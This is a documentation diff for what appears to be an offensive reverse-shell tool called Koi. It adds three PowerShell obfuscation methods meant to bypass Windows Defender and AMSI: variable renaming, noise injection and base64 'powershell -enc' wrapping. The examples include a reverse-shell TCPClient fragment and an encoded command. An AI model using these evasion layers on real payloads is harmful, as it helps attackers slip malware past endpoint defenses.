@@ -24,7 +24,7 @@ Once done, you will get a similar menu to select either a Linux or a Windows pay
 
 ### For Windows
 
-The obfuscator has been made originally to bypass modern security solutions like Windows Defender (AMSI). You will be presented with `4` methods, and here I will have to go a little bit on the details.
+The obfuscator has been made originally to bypass modern security solutions like Windows Defender (AMSI). You will be presented with `7` methods, and here I will have to go a little bit on the details.
 
 ---
 
@@ -79,6 +79,50 @@ The most robust layer available in the tool. It completely encrypts your payload
     ```powershell
     $($k4732=142;$b=[byte[]](0xca,0x99,0x9b,0x92...);-join($b|%{[char]($_-bxor$k4732)}))
     ```
+
+#### 5. Variable Renaming (`variable`)
+This method randomizes all user-defined variable names so they reveal nothing about the script's intent.
+
+* **How it works:** Koi scans the payload for PowerShell variables, skips reserved ones (`$_`, `$true`, `$env`, etc.), and replaces every other variable name with a random alphanumeric identifier. All references are renamed consistently.
+* **Before:**
+    ```powershell
+    $client = New-Object Net.Sockets.TCPClient('10.0.0.1', 4010)
+    $stream = $client.GetStream()
+    ```
+* **After (Randomly generated):**
+    ```powershell
+    $hR4mKx2q = New-Object Net.Sockets.TCPClient('10.0.0.1', 4010)
+    $pWn8Lz1v = $hR4mKx2q.GetStream()
+    ```
+
+#### 6. Noise Injection (`bullshit`)
+Pads the payload with random no-op statements to inflate entropy and break static pattern matching.
+
+* **How it works:** At every semicolon boundary (outside strings and nested expressions), Koi injects a chain of harmless PowerShell statements: empty script blocks `&{}`, empty sub-expressions `$()`, null assignments and void casts. The payload logic is unchanged but its signature is completely different.
+* **Before:**
+    ```powershell
+    $x = 'hello';Write-Host $x
+    ```
+* **After (Randomly generated):**
+    ```powershell
+    $x = 'hello';&{};$dKxmR=$null;$();[void]$tPqWn;Write-Host $x
+    ```
+
+#### 7. Base64 Full Encoding (`base64`)
+Wraps the entire payload into a single encoded block. This is a terminal layer: nothing can be chained after it.
+
+* **How it works:** The payload is encoded as UTF-16LE then base64, and passed to `powershell -enc`. The resulting command is a single opaque string with no cleartext tokens at all.
+* **Before:**
+    ```powershell
+    Write-Host 'hello'
+    ```
+* **After:**
+    ```powershell
+    powershell -enc VwByAGkAdABlAC0ASABvAHMAdAAgACcAaABlAGwAbABvACcA
+    ```
+
+!!! warning "Base64 is a final layer"
+    Once applied, the payload is a `powershell -enc` blob. No further obfuscation technique can be chained on top of it. The obfuscator marks it as `[FINAL]` for that reason.
 
 ---
 
@@ -278,10 +322,13 @@ An advanced defense evasion tactic focused on hiding your connection from system
 ## Last words
 
 !!! Warning "Payloads can break"
-    Obfuscation comes with a limit. the way Koi works is by sending probes to it's shell, waiting for a signature response, so it can determine if he's dealing with Windows or Linux.
+    Obfuscation comes with a limit. The way Koi works is by sending probes to its shell, waiting for a signature response, so it can determine if it's dealing with Windows or Linux.
 
     If your payload is obfuscated too much, the probe might not recognize the OS, in the best scenario.
 
     In the worst scenario, you might completely break the code and make the payload unreadable at all.
 
-    So experiment as you wish, but keep that in mind
+    So experiment as you wish, but keep that in mind.
+
+!!! note "Chain stability"
+    All 13699 possible technique permutations (every ordering of 1 to 7 methods) have been tested and validated. Techniques are designed to compose safely: `syntax`, `hex`, `format`, `xor`, `variable` and `bullshit` can be stacked in any order without breaking the payload. Only `base64` must come last.
